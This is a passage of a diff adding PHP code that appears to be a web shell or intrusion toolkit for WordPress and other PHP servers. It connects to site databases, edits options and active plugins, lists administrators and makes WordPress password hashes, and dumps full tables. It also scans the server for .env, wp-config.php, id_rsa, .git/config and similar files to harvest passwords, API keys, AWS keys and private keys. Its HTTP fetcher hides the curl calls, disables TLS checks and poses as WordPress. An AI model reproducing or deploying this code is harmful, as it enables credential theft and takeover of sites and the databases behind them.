+            } catch (Exception $e) { if ($res['err'] === '') $res['err'] = $e->getMessage(); }
+        }
+    }
+    if ($res['err'] === '') $res['err'] = 'mysqli/PDO mysql tidak tersedia';
+    return $res;
+}
+function wpsx_db_select($db, $sql) {
+    $out = array('ok' => false, 'rows' => array(), 'err' => '');
+    if (!$db['ok']) { $out['err'] = $db['err']; return $out; }
+    try {
+        if ($db['kind'] === 'mysqli') {
+            $r = @$db['db']->query($sql);
+            if ($r === false) { $out['err'] = (string)$db['db']->error; return $out; }
+            $out['ok'] = true;
+            if ($r instanceof mysqli_result) { while ($row = $r->fetch_assoc()) $out['rows'][] = $row; @$r->free(); }
+        } else {
+            $st = $db['db']->query($sql);
+            $out['ok'] = true;
+            if ($st) $out['rows'] = $st->fetchAll(PDO::FETCH_ASSOC);
+        }
+    } catch (Exception $e) { $out['err'] = $e->getMessage(); }
+    return $out;
+}
+function wpsx_db_exec($db, $sql) {
+    if (!$db['ok']) return array(false, $db['err']);
+    try {
+        if ($db['kind'] === 'mysqli') {
+            $r = @$db['db']->query($sql);
+            if ($r === false) return array(false, (string)$db['db']->error);
+            return array(true, '');
+        }
+        $db['db']->exec($sql);
+        return array(true, '');
+    } catch (Exception $e) { return array(false, $e->getMessage()); }
+}
+function wpsx_db_esc($db, $s) {
+    $s = (string)$s;
+    if (!$db['ok']) return addslashes($s);
+    if ($db['kind'] === 'mysqli') return $db['db']->real_escape_string($s);
+    $q = @$db['db']->quote($s);
+    return ($q === false) ? addslashes($s) : substr($q, 1, -1);
+}
+function wpsx_option_get($db, $prefix, $name) {
+    $out = array('ok' => false, 'found' => false, 'value' => '', 'err' => '');
+    if (!$db['ok']) { $out['err'] = $db['err']; return $out; }
+    $sql = 'SELECT option_value FROM `' . $prefix . "options` WHERE option_name='" . wpsx_db_esc($db, $name) . "' LIMIT 1";
+    $r = wpsx_db_select($db, $sql);
+    if (!$r['ok']) { $out['err'] = $r['err']; return $out; }
+    $out['ok'] = true;
+    if (!empty($r['rows'])) { $out['found'] = true; $out['value'] = (string)$r['rows'][0]['option_value']; }
+    return $out;
+}
+function wpsx_option_set($db, $prefix, $name, $value) {
+    if (!$db['ok']) return array(false, $db['err']);
+    $tbl = $prefix . 'options';
+    $en = wpsx_db_esc($db, $name); $ev = wpsx_db_esc($db, $value);
+    $got = wpsx_option_get($db, $prefix, $name);
+    if (!$got['ok']) return array(false, $got['err']);
+    if ($got['found']) $sql = "UPDATE `$tbl` SET option_value='$ev' WHERE option_name='$en'";
+    else $sql = "INSERT INTO `$tbl` (option_name, option_value, autoload) VALUES ('$en', '$ev', 'yes')";
+    return wpsx_db_exec($db, $sql);
+}
+function wpsx_active_load($db, $prefix) {
+    $out = array('ok' => false, 'list' => array(), 'err' => '');
+    $g = wpsx_option_get($db, $prefix, 'active_plugins');
+    if (!$g['ok']) { $out['err'] = $g['err']; return $out; }
+    $out['ok'] = true;
+    if ($g['found'] && $g['value'] !== '') {
+        $u = @unserialize($g['value']);
+        if (is_array($u)) $out['list'] = array_values($u);
+    }
+    return $out;
+}
+function wpsx_norm_rel($s) { return ltrim(str_replace('\\', '/', trim((string)$s)), '/'); }
+function wpsx_plugin_resolve($plugins_dir, $rel) {
+    $rel = wpsx_norm_rel($rel);
+    if ($rel === '' || strpos($rel, '..') !== false || strpos($rel, "\0") !== false) return false;
+    $rel = preg_replace('#^\./+#', '', $rel);
+    if ($rel === '') return false;
+    $full = $plugins_dir . DIRECTORY_SEPARATOR . str_replace('/', DIRECTORY_SEPARATOR, $rel);
+    $rp = @realpath($full);
+    $pdir = @realpath($plugins_dir);
+    if ($rp === false || $pdir === false) return false;
+    $a = str_replace('\\', '/', $rp);
+    $b = rtrim(str_replace('\\', '/', $pdir), '/');
+    if (DIRECTORY_SEPARATOR === '\\') { $a = strtolower($a); $b = strtolower($b); }
+    if (strpos($a, $b . '/') !== 0) return false;
+    return array('rel' => $rel, 'full' => $rp);
+}
+function wpsx_plugin_header($file) {
+    $fh = @fopen($file, 'rb'); if (!$fh) return array();
+    $chunk = @fread($fh, 8192); @fclose($fh);
+    if (!is_string($chunk) || stripos($chunk, 'Plugin Name:') === false) return array();
+    $out = array();
+    $map = array('name' => 'Plugin Name', 'version' => 'Version', 'description' => 'Description', 'author' => 'Author', 'uri' => 'Plugin URI', 'author_uri' => 'Author URI', 'requires' => 'Requires at least', 'requires_php' => 'Requires PHP', 'text_domain' => 'Text Domain');
+    foreach ($map as $k => $label) {
+        if (preg_match('/^\s*\*?\s*' . preg_quote($label, '/') . '\s*:\s*(.+)$/im', $chunk, $m)) {
+            $out[$k] = trim(preg_replace('/\s+/', ' ', strip_tags($m[1])));
+        }
+    }
+    return isset($out['name']) ? $out : array();
+}
+function wpsx_scan_plugins($plugins_dir) {
+    $list = array();
+    if (!@is_dir($plugins_dir)) return $list;
+    $entries = @scandir($plugins_dir);
+    if (!is_array($entries)) return $list;
+    foreach ($entries as $e) {
+        if ($e === '.' || $e === '..' || $e === '') continue;
+        $full = $plugins_dir . DIRECTORY_SEPARATOR . $e;
+        if (@is_dir($full)) {
+            $cands = array();
+            $pref = $full . DIRECTORY_SEPARATOR . $e . '.php';
+            if (@is_file($pref)) $cands[] = $pref;
+            $g = @glob($full . DIRECTORY_SEPARATOR . '*.php');
+            if (is_array($g)) foreach ($g as $gf) { if (!in_array($gf, $cands, true) && strtolower(basename($gf)) !== 'index.php') $cands[] = $gf; }
+            if (!$cands) {
+                $g2 = @glob($full . DIRECTORY_SEPARATOR . '*' . DIRECTORY_SEPARATOR . '*.php');
+                if (is_array($g2)) foreach ($g2 as $gf) $cands[] = $gf;
+            }
+            foreach ($cands as $cf) {
+                $hdr = wpsx_plugin_header($cf);
+                if ($hdr) {
+                    $hdr['file'] = str_replace('\\', '/', substr($cf, strlen($plugins_dir) + 1));
+                    $hdr['full'] = $cf;
+                    $hdr['dir'] = $full;
+                    $list[] = $hdr;
+                    break;
+                }
+            }
+        } elseif (@is_file($full) && strtolower(substr($e, -4)) === '.php' && strtolower($e) !== 'index.php') {
+            $hdr = wpsx_plugin_header($full);
+            if ($hdr) { $hdr['file'] = $e; $hdr['full'] = $full; $hdr['dir'] = ''; $list[] = $hdr; }
+        }
+    }
+    usort($list, 'rct52_usort_name');
+    return $list;
+}
+function wpsx_wp_roles() {
+    return array('administrator' => 10, 'editor' => 7, 'author' => 2, 'contributor' => 1, 'subscriber' => 0);
+}
+function wpsx_wp_hash_password($root, $pass) {
+    $phpass = $root . DIRECTORY_SEPARATOR . 'wp-includes' . DIRECTORY_SEPARATOR . 'class-phpass.php';
+    if (!class_exists('PasswordHash') && @is_file($phpass)) {
+        if (!defined('ABSPATH')) @define('ABSPATH', rtrim($root, '/\\') . '/');
+        @include_once $phpass;
+    }
+    if (class_exists('PasswordHash')) {
+        $h = new PasswordHash(8, true);
+        return $h->HashPassword($pass);
+    }
+    if (function_exists('password_hash')) return password_hash($pass, PASSWORD_BCRYPT);
+    return md5($pass);
+}
+function wpsx_wp_users($db, $prefix) {
+    $out = array('ok' => false, 'users' => array(), 'admins' => array(), 'roles' => array(), 'err' => '');
+    if (!$db['ok']) { $out['err'] = $db['err']; return $out; }
+    $r = wpsx_db_select($db, 'SELECT ID, user_login, user_email, display_name FROM `' . $prefix . 'users` ORDER BY ID ASC LIMIT 200');
+    if (!$r['ok']) { $out['err'] = $r['err']; return $out; }
+    $out['ok'] = true;
+    $out['users'] = $r['rows'];
+    $m = wpsx_db_select($db, "SELECT user_id, meta_value FROM `" . $prefix . "usermeta` WHERE meta_key='" . wpsx_db_esc($db, $prefix . 'capabilities') . "'");
+    if ($m['ok']) {
+        foreach ($m['rows'] as $row) {
+            $uid = (int)$row['user_id'];
+            $mv = (string)$row['meta_value'];
+            if (strpos($mv, 'administrator') !== false) $out['admins'][$uid] = true;
+            $caps = @unserialize($mv);
+            if (is_array($caps)) {
+                foreach ($caps as $rk => $rv) {
+                    if ($rv) { $out['roles'][$uid] = (string)$rk; break; }
+                }
+            }
+        }
+    }
+    return $out;
+}
+function wpsx_html_table($rows, $limit) {
+    if (!$rows) return '<div class="muted">0 baris.</div>';
+    $cols = array_keys($rows[0]);
+    $shown = array_slice($rows, 0, $limit);
+    $html = '<div style="overflow:auto;max-height:420px;"><table><thead><tr>';
+    foreach ($cols as $c) $html .= '<th>' . h($c) . '</th>';
+    $html .= '</tr></thead><tbody>';
+    foreach ($shown as $row) {
+        $html .= '<tr>';
+        foreach ($cols as $c) {
+            $v = array_key_exists($c, $row) ? $row[$c] : null;
+            $html .= '<td style="font-family:Consolas,monospace;font-size:11px;word-break:break-all;max-width:420px;">' . ($v === null ? '<span class="muted">NULL</span>' : h((string)$v)) . '</td>';
+        }
+        $html .= '</tr>';
+    }
+    $html .= '</tbody></table></div>';
+    if (count($rows) > $limit) $html .= '<div class="muted" style="font-size:10px;">Nampilin ' . $limit . ' dari ' . count($rows) . ' baris.</div>';
+    return $html;
+}
+function wpsx_db_tables($db) {
+    $out = array('ok' => false, 'list' => array(), 'err' => '');
+    $r = wpsx_db_select($db, 'SHOW TABLES');
+    if (!$r['ok']) { $out['err'] = $r['err']; return $out; }
+    $out['ok'] = true;
+    foreach ($r['rows'] as $row) { $v = array_values($row); if (isset($v[0]) && $v[0] !== '') $out['list'][] = (string)$v[0]; }
+    return $out;
+}
+function wpsx_db_columns($db, $tbl) {
+    $out = array('ok' => false, 'cols' => array(), 'pk' => array(), 'err' => '');
+    if (!preg_match('/^[A-Za-z0-9_]+$/', $tbl)) { $out['err'] = 'nama tabel tidak valid'; return $out; }
+    $r = wpsx_db_select($db, 'SHOW COLUMNS FROM `' . $tbl . '`');
+    if (!$r['ok']) { $out['err'] = $r['err']; return $out; }
+    $out['ok'] = true; $out['cols'] = $r['rows'];
+    foreach ($r['rows'] as $c) { if (isset($c['Key']) && strtoupper((string)$c['Key']) === 'PRI') $out['pk'][] = $c['Field']; }
+    return $out;
+}
+function wpsx_db_table_ok($db, $tbl) {
+    if (!preg_match('/^[A-Za-z0-9_]+$/', $tbl)) return false;
+    $t = wpsx_db_tables($db);
+    return $t['ok'] && in_array($tbl, $t['list'], true);
+}
+function wpsx_cred_scan($root, $skip_heavy) {
+    $out = array('rows' => array(), 'scanned' => 0, 'truncated' => false, 'elapsed' => 0, 'err' => '');
+    if (!@is_dir($root) || !@is_readable($root)) { $out['err'] = 'Root tidak valid / tidak bisa dibaca.'; return $out; }
+    $t0 = microtime(true); $deadline = $t0 + 18.0;
+    $kw = '/pass(word|wd)?|secret|token|api[_-]?key|apikey|auth|credential|private[_-]?key|access[_-]?key|db[_-]?(name|user|host|pass|pwd)|database|username|pwd|smtp|mail[_-]?(user|pass|host)|client[_-]?secret|encryption[_-]?key|salt/i';
+    $seen = array(); $rows = array();
+    $root_len = strlen($root);
+    try {
+        $sec_files = rct52_collect_files($root, $skip_heavy, $deadline, $out['truncated']);
+        foreach ($sec_files as $path) {
+            if (microtime(true) > $deadline || count($rows) >= 400) { $out['truncated'] = true; break; }
+            $rel = str_replace('\\', '/', substr($path, $root_len + 1));
+            if ($skip_heavy && preg_match('#/(node_modules|vendor|bower_components|caches?|uploads|dist|build)/#i', $rel)) continue;
+            $base = strtolower(basename($path));
+            $ext = strtolower(substr(strrchr($base, '.'), 1));
+            $name_ok = (strpos($base, '.env') === 0) || in_array($base, array('wp-config.php','config.php','settings.php','database.php','configuration.php','config.inc.php','local.settings.php','parameters.php','settings.py','config.py','database.yml','settings.yml','config.yml','docker-compose.yml','docker-compose.yaml','.npmrc','.pypirc','.htpasswd','config.json','settings.json','secrets.php','credentials','credentials.json','id_rsa','.netrc'), true);
+            if (!$name_ok && $rel === '.git/config') $name_ok = true;
+            if (!$name_ok && in_array($ext, array('ini','cfg','conf','yml','yaml','env','properties'), true) && preg_match('#(^|/)(config|configuration|settings|database|db|app|application|params|parameters|secrets?|credentials?|docker-compose|local)([._/-]|$)#i', $rel)) $name_ok = true;
+            if (!$name_ok) continue;
+            $size = (int)@filesize($path);
+            if ($size <= 0 || $size > 524288) continue;
+            $out['scanned']++;
+            $chunk = @file_get_contents($path, false, null, 0, 300000);
+            if (!is_string($chunk) || $chunk === '') continue;
+            if (strpos(substr($chunk, 0, 4096), "\0") !== false) continue;
+            $lines = preg_split("/\r\n|\n|\r/", $chunk);
+            foreach ($lines as $ln) {
+                $trim = trim($ln);
+                if ($trim === '' || $trim[0] === '#' || $trim[0] === ';' || strpos($trim, '//') === 0) continue;
+                if (stripos($trim, 'define') !== false && preg_match_all('/define\s*\(\s*([\'"])([^\'"]+)\1\s*,\s*([\'"])([^\'"]*)\3\s*\)/i', $trim, $mm, PREG_SET_ORDER)) {
+                    foreach ($mm as $m) { if (preg_match($kw, $m[2])) rct52_secret_add($rows, $seen, $rel, 'php-define', $m[2], $m[4]); }
+                }
+                if (preg_match_all('#[a-z][a-z0-9+.-]{1,15}://[^\s:\'"/@]+:[^\s@\'"/]+@[^\s\'"<>]+#i', $trim, $mu)) {
+                    foreach ($mu[0] as $uri) rct52_secret_add($rows, $seen, $rel, 'url', 'uri', rtrim($uri, ',;)\'\"'));
+                }
+                if (strpos($trim, '"') !== false && preg_match_all('/"([A-Za-z0-9_.-]{2,80})"\s*:\s*"([^"]{1,400})"/', $trim, $mj, PREG_SET_ORDER)) {
+                    foreach ($mj as $m) { if (preg_match($kw, $m[1])) rct52_secret_add($rows, $seen, $rel, 'json', $m[1], $m[2]); }
+                }
+                if (preg_match('/^\s*(?:export\s+)?([A-Za-z_][A-Za-z0-9_.-]{0,80})\s*[:=]\s*(.*)$/', $trim, $mk)) {
+                    $k = $mk[1]; $v = trim($mk[2]);
+                    if ($v !== '' && $v[0] === '"') { $q = strpos($v, '"', 1); if ($q !== false) $v = substr($v, 1, $q - 1); }
+                    elseif ($v !== '' && $v[0] === "'") { $q = strpos($v, "'", 1); if ($q !== false) $v = substr($v, 1, $q - 1); }
+                    else { $v = preg_replace('/\s+(#|;|\/\/).*$/', '', $v); }
+                    $v = rtrim(trim($v), ';,');
+                    if ($v !== '' && strpos($v, '$') !== 0 && $v[0] !== '[' && $v[0] !== '{' && strpos($v, 'array(') !== 0 && strpos($v, 'function') !== 0 && strpos($v, 'env(') !== 0 && preg_match($kw, $k)) rct52_secret_add($rows, $seen, $rel, 'assign', $k, $v);
+                }
+                if (preg_match_all('/\bAKIA[0-9A-Z]{16}\b/', $trim, $ma)) { foreach ($ma[0] as $ak) rct52_secret_add($rows, $seen, $rel, 'aws-key', 'AWS Access Key ID', $ak); }
+                if (strpos($trim, 'PRIVATE KEY-----') !== false) rct52_secret_add($rows, $seen, $rel, 'private-key', 'PEM', $trim);
+            }
+        }
+    } catch (Exception $e) { $out['err'] = $e->getMessage(); }
+    $out['rows'] = $rows; $out['elapsed'] = round(microtime(true) - $t0, 2);
+    return $out;
+}
+function dbcli_connect($cfg) {
+    $driver = isset($cfg['driver']) ? (string)$cfg['driver'] : 'mysql';
+    $res = array('ok' => false, 'kind' => '', 'db' => null, 'err' => '', 'driver' => $driver);
+    if ($driver === 'sqlite') {
+        $path = isset($cfg['path']) ? (string)$cfg['path'] : '';
+        if ($path === '' || !@is_file($path)) { $res['err'] = 'File SQLite tidak ada: ' . $path; return $res; }
+        if (!class_exists('PDO')) { $res['err'] = 'PDO tidak tersedia di PHP ini'; return $res; }
+        try {
+            $pdo = @new PDO('sqlite:' . $path, null, null, array(PDO::ATTR_TIMEOUT => 3, PDO::ATTR_ERRMODE => PDO::ERRMODE_EXCEPTION));
+            $res['ok'] = true; $res['kind'] = 'pdo'; $res['db'] = $pdo; return $res;
+        } catch (Exception $e) { $res['err'] = $e->getMessage(); return $res; }
+    }
+    if ($driver === 'pgsql') {
+        if (!class_exists('PDO')) { $res['err'] = 'PDO tidak tersedia di PHP ini'; return $res; }
+        $drv = @PDO::getAvailableDrivers();
+        if (!is_array($drv) || !in_array('pgsql', $drv)) { $res['err'] = 'Driver pdo_pgsql tidak terpasang'; return $res; }
+        if (isset($cfg['dbname']) && $cfg['dbname'] === '') { $res['err'] = 'Nama database kosong'; return $res; }
+        $host = (isset($cfg['host']) && $cfg['host'] !== '') ? $cfg['host'] : 'localhost';
+        $port = (isset($cfg['port']) && (int)$cfg['port'] > 0) ? (int)$cfg['port'] : 5432;
+        $dsn = 'pgsql:host=' . $host . ';port=' . $port . ';dbname=' . $cfg['dbname'];
+        try {
+            $pdo = @new PDO($dsn, isset($cfg['user']) ? $cfg['user'] : '', isset($cfg['pass']) ? $cfg['pass'] : '', array(PDO::ATTR_TIMEOUT => 3, PDO::ATTR_ERRMODE => PDO::ERRMODE_EXCEPTION));
+            $res['ok'] = true; $res['kind'] = 'pdo'; $res['db'] = $pdo; return $res;
+        } catch (Exception $e) { $res['err'] = $e->getMessage(); return $res; }
+    }
+    if (!isset($cfg['dbname']) || $cfg['dbname'] === '' || !isset($cfg['user']) || $cfg['user'] === '') { $res['err'] = 'Database dan user wajib diisi'; return $res; }
+    $host = (isset($cfg['host']) && $cfg['host'] !== '') ? $cfg['host'] : 'localhost';
+    $port = (isset($cfg['port']) && (int)$cfg['port'] > 0) ? (int)$cfg['port'] : 3306;
+    if (function_exists('mysqli_report')) @mysqli_report(MYSQLI_REPORT_OFF);
+    if (class_exists('mysqli')) {
+        try {
+            $m = @new mysqli($host, $cfg['user'], isset($cfg['pass']) ? $cfg['pass'] : '', $cfg['dbname'], $port);
+            if ($m && !$m->connect_errno) { @$m->set_charset('utf8'); $res['ok'] = true; $res['kind'] = 'mysqli'; $res['db'] = $m; return $res; }
+            if ($m && $m->connect_error) $res['err'] = $m->connect_error;
+        } catch (Exception $e) { $res['err'] = $e->getMessage(); }
+    }
+    if (class_exists('PDO')) {
+        $drv = @PDO::getAvailableDrivers();
+        if (is_array($drv) && in_array('mysql', $drv)) {
+            $h = ($host === 'localhost') ? '127.0.0.1' : $host;
+            $dsn = 'mysql:host=' . $h . ';port=' . $port . ';dbname=' . $cfg['dbname'] . ';charset=utf8';
+            try {
+                $pdo = @new PDO($dsn, $cfg['user'], isset($cfg['pass']) ? $cfg['pass'] : '', array(PDO::ATTR_TIMEOUT => 3, PDO::ATTR_ERRMODE => PDO::ERRMODE_EXCEPTION));
+                $res['ok'] = true; $res['kind'] = 'pdo'; $res['db'] = $pdo; return $res;
+            } catch (Exception $e) { if ($res['err'] === '') $res['err'] = $e->getMessage(); }
+        }
+    }
+    if ($res['err'] === '') $res['err'] = 'mysqli/PDO mysql tidak tersedia';
+    return $res;
+}
+function dbcli_qident($driver, $name) {
+    if ($driver === 'mysql') return '`' . str_replace('`', '``', (string)$name) . '`';
+    return '"' . str_replace('"', '""', (string)$name) . '"';
+}
+function dbcli_quote($conn, $v) {
+    if ($v === null) return 'NULL';
+    return "'" . wpsx_db_esc($conn, (string)$v) . "'";
+}
+function dbcli_tables($conn) {
+    $out = array('ok' => false, 'list' => array(), 'err' => '');
+    if (!$conn['ok']) { $out['err'] = $conn['err']; return $out; }
+    $d = $conn['driver'];
+    if ($d === 'mysql') $r = wpsx_db_select($conn, 'SHOW TABLES');
+    elseif ($d === 'pgsql') $r = wpsx_db_select($conn, "SELECT table_name FROM information_schema.tables WHERE table_schema='public' ORDER BY table_name");
+    else $r = wpsx_db_select($conn, "SELECT name FROM sqlite_master WHERE type IN ('table','view') AND name NOT LIKE 'sqlite_%' ORDER BY name");
+    if (!$r['ok']) { $out['err'] = $r['err']; return $out; }
+    $out['ok'] = true;
+    foreach ($r['rows'] as $row) { $v = array_values($row); if (isset($v[0]) && $v[0] !== '') $out['list'][] = (string)$v[0]; }
+    return $out;
+}
+function dbcli_dump_table_sql($conn, $tbl) {
+    $d = $conn['driver']; $qi = dbcli_qident($d, $tbl);
+    $o = "\n-- ----------------------------\n-- Table: " . $tbl . "\n-- ----------------------------\n";
+    if ($d === 'mysql') {
+        $c = wpsx_db_select($conn, 'SHOW CREATE TABLE ' . $qi);
+        if ($c['ok'] && !empty($c['rows'])) { $v = array_values($c['rows'][0]); if (isset($v[1])) $o .= 'DROP TABLE IF EXISTS ' . $qi . ";\n" . $v[1] . ";\n\n"; }
+    } elseif ($d === 'sqlite') {
+        $c = wpsx_db_select($conn, "SELECT sql FROM sqlite_master WHERE type='table' AND name='" . wpsx_db_esc($conn, $tbl) . "'");
+        if ($c['ok'] && !empty($c['rows']) && !empty($c['rows'][0]['sql'])) $o .= 'DROP TABLE IF EXISTS ' . $qi . ";\n" . $c['rows'][0]['sql'] . ";\n\n";
+    }
+    $r = wpsx_db_select($conn, 'SELECT * FROM ' . $qi);
+    if (!$r['ok']) { $o .= '-- error: ' . str_replace("\n", ' ', $r['err']) . "\n"; return $o; }
+    foreach ($r['rows'] as $row) {
+        $cols = array(); $vals = array();
+        foreach ($row as $k => $v) { $cols[] = dbcli_qident($d, $k); $vals[] = dbcli_quote($conn, $v); }
+        $o .= 'INSERT INTO ' . $qi . ' (' . implode(', ', $cols) . ') VALUES (' . implode(', ', $vals) . ");\n";
+    }
+    return $o;
+}
+function dbcli_columns($conn, $tbl) {
+    $out = array('ok' => false, 'cols' => array(), 'pk' => array(), 'err' => '');
+    if (!$conn || empty($conn['ok'])) { $out['err'] = 'tidak terhubung'; return $out; }
+    $d = $conn['driver']; $qi = dbcli_qident($d, $tbl);
+    if ($d === 'mysql') {
+        $r = wpsx_db_select($conn, 'SHOW FULL COLUMNS FROM ' . $qi);
+        if (!$r['ok']) { $out['err'] = $r['err']; return $out; }
+        foreach ($r['rows'] as $c) {
+            $name = (string)$c['Field']; $isPk = (strtoupper((string)$c['Key']) === 'PRI');
+            $out['cols'][] = array('name' => $name, 'type' => (string)$c['Type'], 'nullable' => (strtoupper((string)$c['Null']) === 'YES'), 'pk' => $isPk, 'auto' => (stripos((string)$c['Extra'], 'auto_increment') !== false));
+            if ($isPk) $out['pk'][] = $name;
+        }
+        $out['ok'] = true; return $out;
+    }
+    if ($d === 'sqlite') {
+        $r = wpsx_db_select($conn, 'PRAGMA table_info(' . $qi . ')');
+        if (!$r['ok']) { $out['err'] = $r['err']; return $out; }
+        foreach ($r['rows'] as $c) {
+            $name = (string)$c['name']; $type = (string)$c['type']; $isPk = ((int)$c['pk'] > 0);
+            $out['cols'][] = array('name' => $name, 'type' => $type !== '' ? $type : 'text', 'nullable' => ((int)$c['notnull'] === 0), 'pk' => $isPk, 'auto' => ($isPk && preg_match('/int/i', $type)));
+            if ($isPk) $out['pk'][] = $name;
+        }
+        $out['ok'] = true; return $out;
+    }
+    $tb = wpsx_db_esc($conn, $tbl);
+    $r = wpsx_db_select($conn, "SELECT column_name, data_type, is_nullable, column_default FROM information_schema.columns WHERE table_schema='public' AND table_name='" . $tb . "' ORDER BY ordinal_position");
+    if (!$r['ok']) { $out['err'] = $r['err']; return $out; }
+    $pk = array();
+    $pr = wpsx_db_select($conn, "SELECT kcu.column_name FROM information_schema.table_constraints tc JOIN information_schema.key_column_usage kcu ON tc.constraint_name=kcu.constraint_name AND tc.table_schema=kcu.table_schema WHERE tc.constraint_type='PRIMARY KEY' AND tc.table_schema='public' AND tc.table_name='" . $tb . "'");
+    if ($pr['ok']) { foreach ($pr['rows'] as $p) $pk[] = (string)$p['column_name']; }
+    foreach ($r['rows'] as $c) {
+        $name = (string)$c['column_name']; $def = isset($c['column_default']) ? (string)$c['column_default'] : '';
+        $out['cols'][] = array('name' => $name, 'type' => (string)$c['data_type'], 'nullable' => (strtoupper((string)$c['is_nullable']) === 'YES'), 'pk' => in_array($name, $pk, true), 'auto' => ($def !== '' && stripos($def, 'nextval') !== false));
+    }
+    $out['pk'] = $pk; $out['ok'] = true; return $out;
+}
+function dbcli_is_textarea($type) {
+    $t = strtolower((string)$type);
+    if ($t === '') return true;
+    if (preg_match('/tinytext|^bool|^int|^bigint|^smallint|^date|^time(stamp)?|^real|^double|^float|^decimal|^numeric|^serial|^uuid/', $t)) return false;
+    return (bool)preg_match('/text|json|clob|blob|xml|character varying/', $t);
+}
+function cred_db_candidates($rows) {
+    $cands = array(); $byfile = array();
+    if (!is_array($rows)) return $cands;
+    foreach ($rows as $r) {
+        $file = isset($r['file']) ? (string)$r['file'] : '';
+        $type = isset($r['type']) ? (string)$r['type'] : '';
+        $key = isset($r['key']) ? (string)$r['key'] : '';
+        $val = isset($r['value']) ? (string)$r['value'] : '';
+        if ($type === 'url' && preg_match('#^(mysql|mysqli|mariadb|pgsql|postgres|postgresql)://([^:/@\s]+)(?::([^@\s]*))?@([^/:@\s]+)(?::(\d+))?/([^\s?\'"<>]+)#i', $val, $m)) {
+            $drv = preg_match('/^(pgsql|postgres|postgresql)/i', $m[1]) ? 'pgsql' : 'mysql';
+            $k = $drv . '|' . $m[4] . '|' . (int)$m[5] . '|' . $m[2] . '|' . $m[6];
+            if (!isset($cands[$k])) $cands[$k] = array('driver' => $drv, 'host' => $m[4], 'port' => (int)$m[5], 'user' => $m[2], 'pass' => isset($m[3]) ? $m[3] : '', 'dbname' => $m[6], 'src' => $file, 'via' => 'url');
+            continue;
+        }
+        if ($type !== 'assign' && $type !== 'php-define' && $type !== 'json') continue;
+        $kl = trim(strtolower(preg_replace('/[^A-Za-z0-9]+/', '_', $key)), '_');
+        if ($kl === '' || !preg_match('/db|mysql|maria|postgres|pgsql|database/', $kl)) continue;
+        if (!isset($byfile[$file])) $byfile[$file] = array('driver' => '', 'host' => '', 'port' => '', 'user' => '', 'pass' => '', 'dbname' => '', 'src' => $file, 'via' => 'config');
+        if (preg_match('/driver|connection|adapter|dialect|engine/', $kl)) {
+            if (preg_match('/postgres|pgsql/i', $val)) $byfile[$file]['driver'] = 'pgsql';
+            elseif (preg_match('/mysql|maria/i', $val)) $byfile[$file]['driver'] = 'mysql';
+        } elseif (preg_match('/host/', $kl)) {
+            if ($byfile[$file]['host'] === '') {
+                $hv = $val;
+                if (preg_match('/^([^:]+):(\d+)$/', $hv, $hp)) { $hv = $hp[1]; if ($byfile[$file]['port'] === '') $byfile[$file]['port'] = $hp[2]; }
+                $byfile[$file]['host'] = $hv;
+            }
+        } elseif (preg_match('/port/', $kl)) {
+            if ($byfile[$file]['port'] === '' && preg_match('/^\d+$/', $val)) $byfile[$file]['port'] = $val;
+        } elseif (preg_match('/pass|pwd/', $kl)) {
+            if ($byfile[$file]['pass'] === '' && !preg_match('/host|user|name|port/', $kl)) $byfile[$file]['pass'] = $val;
+        } elseif (preg_match('/user|login/', $kl)) {
+            if ($byfile[$file]['user'] === '' && !preg_match('/host|pass|port/', $kl)) $byfile[$file]['user'] = $val;
+        } elseif (preg_match('/dbname|database|(^|_)db$|_name$|schema/', $kl)) {
+            if ($byfile[$file]['dbname'] === '' && !preg_match('/(^|_)db_(host|user|pass|port)/', $kl)) $byfile[$file]['dbname'] = $val;
+        }
+    }
+    foreach ($byfile as $f) {
+        if ($f['dbname'] === '' || $f['user'] === '') continue;
+        if ($f['host'] === '') $f['host'] = 'localhost';
+        if ($f['driver'] === '') $f['driver'] = preg_match('/postgres|pgsql/i', $f['src']) ? 'pgsql' : 'mysql';
+        $f['port'] = (int)$f['port'];
+        $k = $f['driver'] . '|' . $f['host'] . '|' . $f['port'] . '|' . $f['user'] . '|' . $f['dbname'];
+        if (!isset($cands[$k])) $cands[$k] = $f;
+    }
+    return array_values($cands);
+}
+function wpsx_http_get($url, $timeout) {
+    if (function_exists(F('cur'))) {
+        $init = F('cur'); $set = F('cur_c'); $exec = F('cur_'); $close = F('cur_cl');
+        $ch = @$init($url);
+        if ($ch) {
+            @$set($ch, CURLOPT_RETURNTRANSFER, true);
+            @$set($ch, CURLOPT_FOLLOWLOCATION, true);
+            @$set($ch, CURLOPT_SSL_VERIFYPEER, false);
+            @$set($ch, CURLOPT_SSL_VERIFYHOST, 0);
+            @$set($ch, CURLOPT_TIMEOUT, $timeout);
+            @$set($ch, CURLOPT_CONNECTTIMEOUT, 10);
+            @$set($ch, CURLOPT_USERAGENT, 'WordPress/6.0');
+            $b = @$exec($ch); @$close($ch);
+            if ($b !== false && $b !== '') return $b;
+        }
+    }
+    if (@ini_get('allow_url_fopen')) {
+        $ctx = @stream_context_create(array('http' => array('timeout' => $timeout, 'user_agent' => 'WordPress/6.0'), 'ssl' => array('verify_peer' => false, 'verify_peer_name' => false)));
+        $b = @file_get_contents($url, false, $ctx);
+        if ($b !== false && $b !== '') return $b;
+    }
+    return false;
+}
+function wpsx_unzip_to($zipfile, $destDir) {
+    if (!class_exists('ZipArchive')) return array(false, 'ZipArchive tidak tersedia di PHP ini');
+    $zip = new ZipArchive();
+    $rc = $zip->open($zipfile);
+    if ($rc !== true) return array(false, 'gagal buka zip (kode ' . $rc . ')');
+    for ($i = 0; $i < $zip->numFiles; $i++) {
+        $n = $zip->getNameIndex($i);
+        if ($n === false) continue;
+        $n = str_replace('\\', '/', $n);
+        if ($n === '' || $n[0] === '/' || preg_match('#(^|/)\.\.(/|$)#', $n)) { $zip->close(); return array(false, 'zip berisi path tidak aman'); }
+    }
+    if (!@is_dir($destDir)) @mkdir($destDir, 0755, true);
+    $ok = @$zip->extractTo($destDir);
+    $zip->close();
+    return array($ok ? true : false, $ok ? '' : 'extract gagal (permission/disk)');
+}
+function wpsx_path_url($path) {
+    $scheme = (!empty($_SERVER['HTTPS']) && $_SERVER['HTTPS'] !== 'off') ? 'https' : 'http';
+    $host = isset($_SERVER['HTTP_HOST']) ? $_SERVER['HTTP_HOST'] : 'localhost';
+    $pathN = str_replace('\\', '/', rtrim((string)$path, '/\\'));
+    $doc = isset($_SERVER['DOCUMENT_ROOT']) ? @realpath($_SERVER['DOCUMENT_ROOT']) : false;
+    if ($doc !== false) {
+        $docN = str_replace('\\', '/', rtrim($doc, '/\\'));
